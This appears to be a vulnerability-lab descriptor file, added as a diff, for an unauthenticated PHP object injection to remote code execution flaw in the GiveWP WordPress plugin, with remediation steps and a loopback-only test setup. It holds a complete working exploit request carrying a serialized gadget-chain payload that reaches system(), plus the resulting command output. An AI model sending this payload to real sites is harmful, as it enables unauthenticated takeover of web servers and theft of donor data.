@@ -1,0 +1,107 @@
+id: vt-2026-82222
+
+info:
+  name: "GiveWP - Unauthenticated PHP Object Injection to RCE"
+  author: omarkurt
+  description: |
+    GiveWP donation plugin versions 4.16.5.1 through 4.16.7.1 contain an
+    unauthenticated PHP object injection vulnerability that leads to remote code
+    execution. A GiveWP registration action creates and authenticates a
+    low-privilege donor even when WordPress registration is disabled. That user
+    stores a serialized PHP object graph in their own profile name metadata,
+    which GiveWP later persists in a donation session and revives with an
+    unrestricted maybe_unserialize(). The revived TCPDF/Symfony-Session gadget
+    chain reaches call_user_func_array('system', ...) and executes an
+    attacker-supplied command as the web-server user.
+  type: CVE
+  targets:
+    - givewp
+    - wordpress
+  cve: CVE-2026-82222
+  cwe: CWE-502
+  cvss:
+    score: "10.0"
+    severity: critical
+    metrics: "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:H"
+  affected_versions:
+    - "GiveWP <= 4.16.7.1"
+  fixed_version: "4.16.7.2"
+  tags:
+    - givewp
+    - wordpress
+    - wp-plugin
+    - deserialization
+    - object-injection
+    - rce
+    - unauthenticated
+    - cve-2026
+  references:
+    - https://vulnerabletarget.com/VT-2026-82222
+    - https://patchstack.com/articles/unauthenticated-php-object-injection-to-remote-code-execution-on-givewp/
+    - https://www.cve.org/CVERecord?id=CVE-2026-82222
+    - https://github.com/impress-org/givewp/commit/845acaa76feca99cc4c0eddfe2af908f8b69d1ac
+    - https://wordpress.org/plugins/give/
+
+vulnerabilities:
+  - id: object_injection_rce
+    name: "Object injection via donor profile name metadata reaching system()"
+    cwe: CWE-502
+    endpoint: /wp-admin/profile.php
+    method: POST
+    param: last_name
+    location: body
+    auth_required: false
+    description: |
+      After unauthenticated registration through give_action=user_register, the
+      donor stores a serialized TCPDF object graph in last_name. GiveWP saves it
+      in a donation purchase session and later calls maybe_unserialize() without
+      allowed_classes restriction. Automatic destruction of the TCPDF object
+      iterates a Symfony Session whose storage is a GiveWP DonorFactory, routing
+      getBag($attributeName) through ProviderForwarder::__call to system(),
+      executing attributeName as a shell command.
+    request: |
+      POST /wp-admin/profile.php HTTP/1.1
+      Host: {{Hostname}}
+      Content-Type: application/x-www-form-urlencoded
+      Cookie: <donor auth cookie from give_action=user_register>
+
+      _wpnonce={{profile_nonce}}&from=profile&action=update&user_id={{user_id}}&first_name=Test&last_name=O%3A5%3A%22TCPDF%22%3A2%3A%7Bs%3A7%3A%22file_id%22%3Bs%3A1%3A%22x%22%3Bs%3A9%3A%22imagekeys%22%3BO%3A61%3A%22Give%5C%5C%5C%5CVendors%5C%5C%5C%5CSymfony%5C%5C%5C%5CComponent%5C%5C%5C%5CHttpFoundation%5C%5C%5C%5CSession%5C%5C%5C%5CSession%22%3A2%3A%7Bs%3A7%3A%22storage%22%3BO%3A36%3A%22Give%5C%5C%5C%5CTestData%5C%5C%5C%5CFactories%5C%5C%5C%5CDonorFactory%22%3A1%3A%7Bs%3A15%3A%22loadedProviders%22%3Ba%3A1%3A%7Bs%3A6%3A%22getBag%22%3Bs%3A6%3A%22system%22%3B%7D%7Ds%3A13%3A%22attributeName%22%3Bs%3A2%3A%22id%22%3B%7D%7D
+    response: |
+      HTTP/1.1 500 Internal Server Error
+      Content-Type: text/html
+
+      uid=33(www-data) gid=33(www-data) groups=33(www-data)
+
+technical: |
+  GiveWP 4.16.5.1 exposes a user_register action that authenticates a new donor
+  even when users_can_register is 0. The donor writes a serialized graph to its
+  own last_name. Give\Helpers\Utils::maybeSafeUnserialize() first decodes it
+  with allowed_classes => false, but a later serialization preserves the class
+  names, and includes/class-give-session.php revives the graph with an
+  unrestricted maybe_unserialize(). TCPDF::__destruct() iterates the untyped
+  $imagekeys, which is a Symfony Session; foreach triggers getIterator() ->
+  getBag($attributeName) -> DonorFactory::__call('getBag') ->
+  call_user_func_array('system', [$attributeName]). Four literal backslashes in
+  the HTTP carrier survive two stripping passes (4 -> 2 -> 1).
+
+impact: |
+  An unauthenticated attacker runs arbitrary operating-system commands as the
+  WordPress web-server user, leading to full application and data compromise.
+
+remediation:
+  - "Update GiveWP to 4.16.7.2 or later."
+  - "Audit user metadata and GiveWP sessions for serialized TCPDF, Symfony Session, or loadedProviders graphs."
+  - "Disable PHP command-execution functions (system, exec, passthru) where not required."
+
+poc:
+  nuclei:
+    - "vt-2026-82222.nuclei.yaml"
+
+providers:
+  docker-compose:
+    path: "docker-compose.yaml"
+
+post-install:
+  - "First start downloads GiveWP 4.16.5.1 from wordpress.org and provisions WordPress; allow ~1-2 minutes."
+  - "Target (loopback only): http://127.0.0.1:8089"
+  - "Run: nuclei -t vt-2026-82222.nuclei.yaml -u http://127.0.0.1:8089"
